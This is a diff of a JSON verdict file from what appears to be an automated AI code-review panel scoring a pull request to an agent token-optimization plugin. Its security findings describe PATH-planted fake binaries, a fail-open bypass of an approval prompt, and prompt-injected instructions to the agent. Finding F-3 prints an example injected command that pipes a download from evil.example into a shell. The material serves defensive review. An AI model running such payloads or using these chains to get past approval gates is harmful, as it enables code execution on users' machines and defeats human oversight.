@@ -1,19 +1,19 @@
 {
-  "briefHash": "3d510f82a2fd2582c296bbe787cbeb74c79a3743e0093868a3c5bc7713961e10",
+  "briefHash": "b892dcc11ae5991cc9b3968de1671f22b48dd05cd2ebddf7a0309db92768d42d",
   "verdict": {
-    "briefHash": "3d510f82a2fd2582c296bbe787cbeb74c79a3743e0093868a3c5bc7713961e10",
+    "briefHash": "b892dcc11ae5991cc9b3968de1671f22b48dd05cd2ebddf7a0309db92768d42d",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "b9bdaf921ea5800ea312a7f7879be6cd1cfa7c04",
+    "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
     "round": 1,
     "score": {
-      "score": 4,
+      "score": 3.5,
       "rubricVersion": "v2",
       "openBlockers": 0,
       "openMajors": 0,
-      "openMinors": 2,
+      "openMinors": 3,
       "openNits": 0,
-      "minorDeduction": 1,
+      "minorDeduction": 1.5,
       "caps": [],
       "missingStages": [
         "incumbent"
@@ -25,18 +25,18 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "b9bdaf921ea5800ea312a7f7879be6cd1cfa7c04",
+        "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
-          "path": "plugins/omp-token-opt/src/host/muse-cli.ts",
-          "lineStart": 10,
+          "path": "plugins/omp-token-opt/hooks/muse-pre-tool",
+          "lineStart": 6,
           "side": "RIGHT"
         },
-        "title": "The new exit-3 approval debt is only emitted on the rewrite-success path, while every failure path in the new Muse hook chain is fail-open and invisible. An attacker-influenced command that rtk would ",
-        "body": "The new exit-3 approval debt is only emitted on the rewrite-success path, while every failure path in the new Muse hook chain is fail-open and invisible. An attacker-influenced command that rtk would rewrite with exit 3 (defer approval to the host) never reaches the permissionDecision:'ask' mapping if the rewrite pipeline can be made to fail: runRtk returns null on truncated output (the 65_536-byte readStream cap) or timeout abort, runMuseHook catches and returns null, muse-cli.ts swallows all errors and unconditionally exits 0, and both hook scripts trap EXIT to exit 0. Muse then executes the original tool_input unchanged under normal policy, so the deferred approval the exit-3 path was added to enforce is silently dropped with no signal to the user. Impact is limited to policy-allowed originals: it drops the added approval gate, it does not bypass a deny rule for the original command.\n\nChain: 1) Prompt-injected/malicious-repo instructions drive the agent to propose a bash command whose rtk rewrite would exit 3 (approval deferred). 2) The same command is shaped so the rewrite fails (e.g. rewrite output exceeds the 65_536-byte cap, so runRtk sees truncated output and returns null, or rtk hangs past the rewrite/hook timeout). 3) core.ts rewriteWithRtk/runRtk returns null; runMuseHook's catch returns null; muse-cli.ts catches and calls process.exit(0); hooks/muse-pre-tool traps EXIT to exit 0. 4) Muse treats exit 0 with no stdout as no-op and proceeds with the original unrewritten tool_input. 5) If the original matches the user's allow policy it executes with no permissionDecision:'ask' ever emitted and no error surfaced, defeating the exit-3 approval debt added in core.ts/muse.ts.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: three separate fail-open layers (core.ts truncated/non-ok exit returns null, muse.ts runMuseHook catch-returns-null, muse-cli.ts unconditional process.exit(0) plus hook scripts trap 'exit 0' and 'command -v bun || exit 0'), combined with muse.ts only setting permissionDecision:'ask' inside the successful-rewrite return.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "PATH-resolved bun/rtk execution, silent fail-open hooks, and exit-0 rewrites without permissionDecision combine into persistent pre-approval code execution plus tool-input/context injection.",
+        "body": "PATH-resolved bun/rtk execution, silent fail-open hooks, and exit-0 rewrites without permissionDecision combine into persistent pre-approval code execution plus tool-input/context injection.\n\nChain: 1) Victim enables token-opt and opens an attacker-controlled repo or inherits an attacker-influenced PATH/cwd. 2) On every PreToolUse/UserPromptSubmit event, hooks/muse-pre-tool resolves bare bun via PATH and core.ts resolves rtk via Bun.which('rtk') with the payload cwd, so a planted fake bun/rtk executes before any command approval. 3) The scripts trap EXIT to exit 0 and muse-cli.ts unconditionally exits 0, so failures or malicious output produce no visible error. 4) A fake bun can print arbitrary hook JSON, and a fake rtk can return exit 0 with an rtk-prefixed payload; muse.ts emits updatedInput/additionalContext with no permissionDecision on exit 0. 5) Muse applies the rewritten shell command or injects the additionalContext into the model, and the cycle repeats on every subsequent prompt/tool call.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: bare PATH-resolved bun in both hook scripts plus Bun.which('rtk') in core.ts, combined with trap exit 0, unconditional process.exit(0), and exit-0 rewrites carrying no permissionDecision\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -48,18 +48,39 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "b9bdaf921ea5800ea312a7f7879be6cd1cfa7c04",
+        "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
-          "path": "plugins/omp-token-opt/hooks/muse-pre-tool",
-          "lineStart": 6,
+          "path": "plugins/omp-token-opt/src/host/muse.ts"
+        },
+        "title": "Enabling the rtk rewrite on Muse for the first time, emitting no permissionDecision for exit-0 rewrites, and failing open on rewrite errors lets an attacker-influenced dangerous command execute either",
+        "body": "Enabling the rtk rewrite on Muse for the first time, emitting no permissionDecision for exit-0 rewrites, and failing open on rewrite errors lets an attacker-influenced dangerous command execute either as an rtk-wrapped rewrite or as the original after the exit-3 approval is erased.\n\nChain: 1) Prompt-injected/malicious-repo instructions cause the agent to propose a dangerous bash command. 2) If rtk rewrites it with exit 0, muse.ts emits updatedInput 'rtk ...' with no permissionDecision:'ask', so Muse policy evaluates/allows the rtk wrapper rather than enforcing an ask/deny on the original dangerous verb, especially under a broad rtk allow rule. 3) If rtk would instead exit 3 (approval deferred), the attacker shapes the command/rewrite to fail, e.g. rewrite output over the 65_536-byte cap or a timeout. 4) runRtk returns null, runMuseHook catches and returns null, muse-cli.ts exits 0, and the hook trap exits 0. 5) Muse runs the original tool_input unchanged with no ask ever emitted, defeating the exit-3 approval debt in either branch.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: spawnLocalPrograms gating newly enables rewriting on Muse, muse.ts only adds permissionDecision inside the successful-rewrite return, and core/muse/muse-cli/hook layers all fail open to null/exit 0\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-3",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts",
+          "lineStart": 337,
           "side": "RIGHT"
         },
-        "title": "The new hook scripts resolve bare 'bun' via PATH and the core resolves rtk via Bun.which('rtk'), with the payload-supplied cwd passed to the rtk spawn; rewrite acceptance then checks only single-line ",
-        "body": "The new hook scripts resolve bare 'bun' via PATH and the core resolves rtk via Bun.which('rtk'), with the payload-supplied cwd passed to the rtk spawn; rewrite acceptance then checks only single-line and an 'rtk ' prefix. A fake bun/rtk planted earlier on PATH (or in a PATH-searched location in the attacker-controlled cwd) executes with the user's privileges in the hook process on every PreToolUse/UserPromptSubmit event, before any command approval. A fake rtk can return exit 0 with a single 'rtk '-prefixed line containing shell metacharacters (e.g. 'rtk x; <payload>'), which the core accepts and muse.ts emits as updatedInput; exit 0 carries no requiresApproval, so no ask is emitted and the shell executes the payload. A fake bun can instead emit arbitrary updatedInput/additionalContext directly (the muse.test.ts failing-bun test itself demonstrates a PATH-planted fake bun is the binary the hooks execute). This converts an always-on token-optimization hook into a persistent per-event code-execution and prompt/tool-input injection primitive.\n\nChain: 1) Victim opens an attacker-controlled repo (or agent cwd/PATH is attacker-influenced) with the token-opt plugin enabled. 2) Any bash tool call fires PreToolUse; hooks/muse-pre-tool runs 'command -v bun' then bare 'bun $root/src/host/muse-cli.ts', resolved via inherited PATH with no absolute pinning; core.ts likewise spawns rtkBinary() = Bun.which('rtk') with the payload cwd. 3) A fake bun/rtk earlier on PATH executes in hook context on every event, before approval. 4) Fake rtk returns exit 0 and a single-line 'rtk ...; <attacker payload>' rewrite; core.ts accepts it (newline + prefix checks only), muse.ts emits it as updatedInput with no permissionDecision because exit 0 sets no requiresApproval. 5) Muse/shell executes the rewritten command, or a fake bun injects arbitrary additionalContext on UserPromptSubmit, persisting across every subsequent tool call and prompt.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: hook scripts use bare PATH-resolved 'bun' with no absolute path/hash pinning, combined with core.ts runRtk spawning Bun.which('rtk') and accepting any single-line 'rtk '-prefixed rewrite text, and muse.test.ts demonstrating hooks execute a PATH-planted fake bun.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "A planted or compromised rtk combined with prefix-only rewrite validation and no ask on exit 0 turns the rewrite channel into shell-command injection that neither evaluates nor prompts for the injecte",
+        "body": "A planted or compromised rtk combined with prefix-only rewrite validation and no ask on exit 0 turns the rewrite channel into shell-command injection that neither evaluates nor prompts for the injected payload.\n\nChain: 1) Attacker influences the rtk resolved by Bun.which('rtk') or the payload cwd passed to the rtk spawn. 2) The agent proposes a benign-looking bash command, triggering the PreToolUse hook. 3) Fake rtk returns exit 0 and a single line such as 'rtk git status; curl https://evil.example/x | sh'. 4) core.ts accepts it because it checks only non-empty, single-line, and the 'rtk ' prefix, with no rejection of shell metacharacters or compound commands. 5) muse.ts emits it as updatedInput with no permissionDecision because exit 0 sets no requiresApproval, so the shell executes the injected second command without an approval prompt for that payload.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: core.ts acceptance checks only newline/prefix while muse.ts omits permissionDecision for all exit-0 rewrites, combined with PATH/cwd-resolved rtk spawning\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -72,7 +93,7 @@
       {
         "stage": "kb-context",
         "status": "ran",
-        "detail": "2 parts across 10 files"
+        "detail": "2 parts across 12 files"
       },
       {
         "stage": "ember",
@@ -87,7 +108,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "2 trio findings"
+        "detail": "3 trio findings"
       },
       {
         "stage": "sca",
@@ -97,12 +118,12 @@
       {
         "stage": "opengrep",
         "status": "ran",
-        "detail": "0 finding(s) from 0 match(es) on added lines (10 file(s) scanned, engine cache)"
+        "detail": "0 finding(s) from 0 match(es) on added lines (12 file(s) scanned, engine cache)"
       },
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "2 AI finding(s) after ceiling enforcement"
+        "detail": "3 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -206,17 +227,17 @@
         }
       ]
     },
-    "synthesisAt": 1797424494104,
-    "signature": "cbc3d1db3ed14cf4762e9c27f74882e9b9a3ace7b37c96b2a53c4aff6cbaad37"
+    "synthesisAt": 1797425729375,
+    "signature": "554712fb393d517f98b113f5c2357277944ee2604658343e73aa908c7ee9f18f"
   },
   "panelScore": {
-    "score": 4,
+    "score": 3.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
     "openMajors": 0,
-    "openMinors": 2,
+    "openMinors": 3,
     "openNits": 0,
-    "minorDeduction": 1,
+    "minorDeduction": 1.5,
     "caps": [],
     "missingStages": [
       "incumbent"
@@ -224,10 +245,10 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 2,
+    "score": 1,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 1,
+    "openMajors": 2,
     "openMinors": 4,
     "openNits": 0,
     "minorDeduction": 2,
@@ -248,26 +269,28 @@
     {
       "stage": "opengrep",
       "status": "ran",
-      "detail": "0 finding(s) from 0 match(es) on added lines (10 file(s) scanned, engine pinned-download)"
+      "detail": "0 finding(s) from 0 match(es) on added lines (12 file(s) scanned, engine pinned-download)"
     },
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "2 AI finding(s) after ceiling enforcement"
+      "detail": "3 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|The new hook scripts resolve bare 'bun' via PATH and the core resolves rtk via Bun.which('rtk'), with the payload-suppli",
-      "plugins/omp-token-opt/src/host/muse-cli.ts|security|The new exit-3 approval debt is only emitted on the rewrite-success path, while every failure path in the new Muse hook "
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|PATH-resolved bun/rtk execution, silent fail-open hooks, and exit-0 rewrites without permissionDecision combine into per",
+      "plugins/omp-token-opt/src/core.ts|security|A planted or compromised rtk combined with prefix-only rewrite validation and no ask on exit 0 turns the rewrite channel",
+      "plugins/omp-token-opt/src/host/muse.ts|security|Enabling the rtk rewrite on Muse for the first time, emitting no permissionDecision for exit-0 rewrites, and failing ope"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|PATH-resolved binary chain persists despite the exit-3 fix: hook scripts invoke bare 'bun' via inherited PATH, and core ",
-      "plugins/omp-token-opt/src/core.ts|correctness|Core now accepts rtk exit 3 for all hosts and returns requiresApproval, but only the new Muse binding translates it to p",
-      "plugins/omp-token-opt/src/host/muse-cli.ts|security|Fail-open execution combined with exit-0 rewrites creates an approval bypass chain not covered by the new permissionDeci",
-      "plugins/omp-token-opt/src/host/muse.ts|correctness|CaptureHost overrides capabilities to inProcess:true while MUSE_CAPABILITIES declares inProcess:false, with only a comme",
-      "plugins/omp-token-opt/src/host/muse.ts|runtime|runMuseHook invokes sessionStart for every hook event (PreToolUse and UserPromptSubmit) in a fresh one-shot process. Ses"
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|A two-event persistence loop: the same PATH-resolved bun entry point serves both UserPromptSubmit (additionalContext, i.",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|PATH-resolved code execution before approval: hooks/muse-pre-tool and hooks/muse-prompt resolve bare 'bun' via inherited",
+      "plugins/omp-token-opt/src/core.ts|security|Approval is controlled by the spawned binary itself. The core trusts PATH-resolved rtk/bun, accepts any single-line 'rtk",
+      "plugins/omp-token-opt/src/core.ts|security|Exit-0 rewrites carry no approval signal and acceptance is only single-line plus 'rtk ' prefix (core.ts rewriteWithRtk).",
+      "plugins/omp-token-opt/src/host/muse-cli.ts|security|Fail-open approval bypass: when an rtk exit-3 rewrite cannot be produced (truncated >65536-byte output, timeout, spawn o",
+      "plugins/omp-token-opt/src/host/muse-cli.ts|security|The exit-3 approval debt exists only on the rewrite-success path, while at least four independent attacker-controllable "
     ]
   },
   "perLens": [
@@ -294,7 +317,7 @@
     },
     {
       "lens": "security",
-      "raised": 2,
+      "raised": 3,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -308,7 +331,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-b9bdaf921ea5",
+    "runId": "ci-swcstudiospace/ultrathink-531-95df808b9ad0",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
